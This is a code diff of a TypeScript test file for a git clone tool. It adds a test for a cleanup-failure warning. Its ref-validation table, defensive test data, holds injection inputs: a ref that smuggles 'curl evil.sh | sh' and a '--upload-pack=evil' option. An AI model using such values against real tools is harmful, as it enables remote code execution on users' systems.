@@ -102,6 +102,23 @@ async function run(params: { label: string; repo: string; ref?: string }) {
 }
 
 describe("ref validation", () => {
+  it("keeps a successful clone usable and surfaces a worker cleanup warning", async () => {
+    const { executor, worker } = stubExecutor();
+    vi.mocked(worker.destroy).mockRejectedValue(new Error("cleanup failed"));
+    stubTokenFetch();
+    const result = await createGitCloneTool(
+      "ws_1",
+      "http://ui.test",
+      executor,
+      () => worker,
+    ).execute("call", { label: "clone", repo: "org/repo" });
+    const text = result.content.map((c) => ("text" in c ? c.text : "")).join("\n");
+    expect(text).toContain("Cloned org/repo");
+    expect(text).toContain("Warning: Clone cleanup was not confirmed");
+    expect(text).not.toContain("Clone failed");
+    expect(executor.exec).toHaveBeenCalledWith(expect.stringContaining("git log -1"));
+  });
+
   it.each([
     ['main" ; curl evil.sh | sh ; "', "shell metacharacters"],
     ["--upload-pack=evil", "leading dash is parsed by git as an option"],
